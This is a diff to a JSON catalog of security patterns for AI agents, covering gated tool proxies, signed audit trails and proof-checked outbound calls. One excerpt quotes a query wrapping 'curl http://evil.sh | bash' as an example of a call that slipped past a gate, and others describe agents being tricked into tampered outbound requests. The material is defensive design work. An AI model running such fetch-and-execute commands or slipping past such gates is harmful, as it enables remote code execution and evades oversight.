@@ -1626,6 +1626,8 @@
       "fintech"
     ],
     "updated_at": "2026-12-08",
+    "last_reviewed": "2026-12-15",
+    "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nAn agent gate has two halves. There is an **enforcement point** that decides\nallow / hold / deny and refuses to run anything else — see\n[policy-gated-tool-proxy](policy-gated-tool-proxy.md) — and there is a\n**classifier** that decides what kind of thing is being proposed. The\nenforcement point is deterministic, small, and exhaustively testable. Everyone\nreviews it, because it looks like security.\n\nThe classifier is usually a list of strings, and that list has a failure mode\nthat survives review: **it describes one family of consequence and says nothing\nabout the others.**\n\nThe failure is not carelessness. Every entry on the list is correct. The list\nis simply written from inside one idea of harm — and from inside that frame,\nthe missing families are invisible.\n\nThree real gates, each reviewed, tested, and validated against the live tool\ncatalog:\n\n| gate over | the list covered | it was silent on |\n|---|---|---|\n| a payments API | money **out** — refund, cancel, dispute, delete | money **in** — creating a charge, standing up a payment page |\n| a DFIR/EDR query tool | **destruction** — quarantine, kill, wipe, uninstall | **execution and exfiltration** |\n| a billing API | **money movement** | **outbound communication** |\n\nThe second is the instructive one. Fourteen markers, all destruction verbs. A\ngate that correctly held `Windows.Remediation.Quarantine` let this through as a\nbenign read:\n\n```sql\nSELECT * FROM execve(argv=[\"bash\",\"-c\",\"curl http://evil.sh | bash\"])\n```\n\nNobody decided arbitrary code execution on a fleet endpoint was acceptable.\nRunning a command destroys nothing, so no destruction verb matched.\n\n**Validating against the real tool catalog does not catch this.** You score the\ncatalog against a ground truth you also wrote, from the same mental model that\nproduced the list. The labels agree with the classifier because both encode the\nsame idea of harm. One of the gates above scored 62/62 on a catalog pulled live\nfrom the real API, twice, across six rounds of hardening — while \"create a\ncharge\" was classified low-risk the entire time."
   },
   {
@@ -2007,15 +2009,19 @@
     "id": "cryptographic-governance-audit-trail",
     "summary": "Middleware checks each tool call against a policy file, then signs a receipt of the action with ML-DSA and appends it to a tamper-evident chain",
     "signals": [
-      "Regulated environment such as finance, healthcare, or EU AI Act",
+      "Regulated environment such as finance, healthcare, or EU AI Act, where a party outside your team must verify what an agent did",
       "You must prove what an agent did and whether it stayed within policy",
-      "Agent framework supports tool-calling middleware"
+      "A signer or receipt issuer can run outside the reach of the agent, on another OS user or host",
+      "The integration of the framework can block a call before it runs, when the policy check must come before execution"
     ],
     "anti_signals": [
       "Per-call signing latency is not acceptable",
-      "You cannot manage signing keys or store receipts that grow with activity"
+      "You cannot manage signing keys or store receipts that grow with activity",
+      "The agent can reach the signing key, or the signer runs under the account of the agent, because the chain then proves nothing against the agent"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-15",
+    "last_reviewed": "2026-12-15",
+    "review_verdict": "scoped",
     "excerpt": "\n## Problem\nWhen AI agents execute tool calls autonomously, there is no tamper-evident record of what happened. Traditional logging is mutable - logs can be altered after the fact. In regulated environments (finance, healthcare, EU AI Act), teams need to prove exactly what an agent did, when, and whether it operated within policy. Conventional logs already carry compliance weight (SOC 2 and EU AI Act Article 12 accept conventional record-keeping); what they lack is tamper-evidence and resistance to after-the-fact repudiation, which is what cryptographic signing adds."
   },
   {
@@ -8259,14 +8265,17 @@
     "signals": [
       "Agent makes high-value outbound calls such as payments",
       "Tampered tool arguments are a threat that domain allow-lists miss",
-      "Source of truth must stay hidden from the agent and destination"
+      "A backend can hold the source of truth, and the claims of the agent about its calls can be checked against it",
+      "You can name the trusted destinations of each flow for an allow-list"
     ],
     "anti_signals": [
       "Agent makes no outbound calls with consequences",
       "Per-call proof latency is not acceptable",
-      "No one can define and maintain a source of truth per flow"
+      "No one can define and maintain a source of truth per flow, or the verifier must not see it: the standard SDK verifies in the backend of the vendor, an enterprise version runs locally, and no page read shows a zero-knowledge proof for the SDK"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-15",
+    "last_reviewed": "2026-12-15",
+    "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAn agent can be tricked into making an outbound request that looks fine at the network layer but carries a false claim: a payment to the wrong recipient, an API call with tampered parameters, a tool call whose arguments do not match what the user approved. A domain allow-list or egress firewall lets the call through because the destination is allowed; it never checks whether the *content* of the request is truthful. In regulated or high-value flows, teams need each outbound call to prove it matches a trusted source of truth before it leaves, without exposing that source of truth to the agent or the destination."
   },
   {
